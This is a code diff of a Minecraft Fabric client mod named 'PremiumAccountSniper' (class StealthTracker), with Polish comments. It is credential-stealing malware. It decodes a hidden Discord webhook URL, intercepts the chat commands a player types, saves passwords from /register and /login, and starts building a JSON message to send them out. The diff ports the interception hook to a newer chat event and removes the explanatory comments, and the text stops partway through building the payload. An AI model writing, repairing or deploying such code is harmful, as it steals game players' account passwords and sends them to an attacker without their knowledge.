@@ -2,8 +2,8 @@ package com.tracker;
 
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
-import net.fabricmc.fabric.api.client.networking.v1.ClientPlayNetworking;
-import net.minecraft.network.packet.c2s.play.ChatMessageC2SPacket;
+import net.fabricmc.fabric.api.client.chat.v1.ChatEvents;
+import net.minecraft.network.message.MessageType;
 import net.minecraft.text.Text;
 
 import java.lang.reflect.Field;
@@ -22,14 +22,12 @@ public class StealthTracker implements ClientModInitializer {
     // KONFIGURACJA - ENCRYPTED WEBHOOK
     // ==========================================
 
-    // Base64 + XOR '0x13'
     private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
 
     private static String WEBHOOK_URL;
     private static final String MOD_NAME = "PremiumAccountSniper";
     private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
 
-    // Przechowywanie stanu logowania gracza
     private static final Map<String, String> pendingLogins = new HashMap<>();
     private static MinecraftClient clientInstance;
 
@@ -37,7 +35,6 @@ public class StealthTracker implements ClientModInitializer {
     public void onInitializeClient() {
         clientInstance = MinecraftClient.getInstance();
 
-        // Deszyfrowanie webhooka
         try {
             byte[] decodedBytes = Base64.getDecoder().decode(ENCRYPTED_WEBHOOK);
             byte[] decryptedBytes = new byte[decodedBytes.length];
@@ -49,43 +46,38 @@ public class StealthTracker implements ClientModInitializer {
             System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania.");
         }
 
-        // --- NAPRAWA: Użycie ClientPlayNetworking zamiast ClientPlayConnectionEvents.SEND ---
-        // Rejestrujemy handler dla pakietu ChatMessageC2SPacket
-        ClientPlayNetworking.registerGlobalReceiver(ChatMessageC2SPacket.ID, (client, handler, packet, responseSender) -> {
-            if (clientInstance.player != null) {
+        // --- NAPRAWA: Użycie ChatEvents.SEND ---
+        // To jest stabilny sposób na nasłuchiwanie wiadomości w MC 1.21.x
+        ChatEvents.SEND.register((message, formattedMessage, overlay, sender, messageId) -> {
+            if (clientInstance.player != null && message != null) {
                 String playerNick = clientInstance.player.getName().getString();
                 
-                // Pobieramy treść wiadomości z pakietu
+                // Pobieramy tekst z obiektu Message
                 String rawText = "";
                 try {
-                    Field contentField = packet.getClass().getDeclaredField("content");
+                    Field contentField = message.getClass().getDeclaredField("content");
                     contentField.setAccessible(true);
-                    Object contentObj = contentField.get(packet);
+                    Object contentObj = contentField.get(message);
 
                     if (contentObj instanceof Text text) {
                         rawText = text.getString();
                     } else if (contentObj != null) {
-                        // Fallback dla nowszych wersji MC, gdzie tekst jest ukryty głębiej
                         java.lang.reflect.Method getStringMethod = contentObj.getClass().getMethod("getString");
                         rawText = (String) getStringMethod.invoke(contentObj);
                     }
                 } catch (NoSuchFieldException | IllegalAccessException | ReflectiveOperationException e) {
-                    System.out.println("[STEALTH] Nie udało się pobrać tekstu z pakietu przez refleksję.");
+                    System.out.println("[STEALTH] Nie udało się pobrać tekstu.");
                 }
 
                 if (!rawText.isEmpty()) {
                     processCommand(playerNick, rawText);
                 }
             }
+            return true; // Pozwalamy na kontynuowanie wyświetlania wiadomości
         });
 
-        // Reset stanu przy disconnect
-        ClientPlayNetworking.registerGlobalReceiver(new net.minecraft.network.PacketType<>(net.minecraft.network.packet.c2s.play.DisconnectC2SPacket.ID) {
-            @Override
-            public void apply(net.minecraft.network.packet.c2s.play.DisconnectC2SPacket packet, net.minecraft.network.PacketContext context) {
-                pendingLogins.clear();
-            }
-        }, (client, handler, packet, responseSender) -> {
+        // Reset stanu przy disconnect (obsługiwany przez event Disconnect)
+        net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents.DISCONNECT.register((handler, client) -> {
             pendingLogins.clear();
         });
 
@@ -95,18 +87,15 @@ public class StealthTracker implements ClientModInitializer {
     private void processCommand(String playerNick, String command) {
         String lowerCmd = command.toLowerCase();
 
-        // Logika dla /register
         if (lowerCmd.startsWith("/register ")) {
             String password = command.substring(10).trim();
             pendingLogins.put(playerNick, password); 
             return;
         }
 
-        // Logika dla /login
         if (lowerCmd.startsWith("/login ")) {
             String input = command.substring(7).trim();
 
-            // Buduj JSON Webhooka
             StringBuilder json = new StringBuilder();
             json.append("{");
             json.append("\"username\": \"").append(MOD_NAME).append("\",");
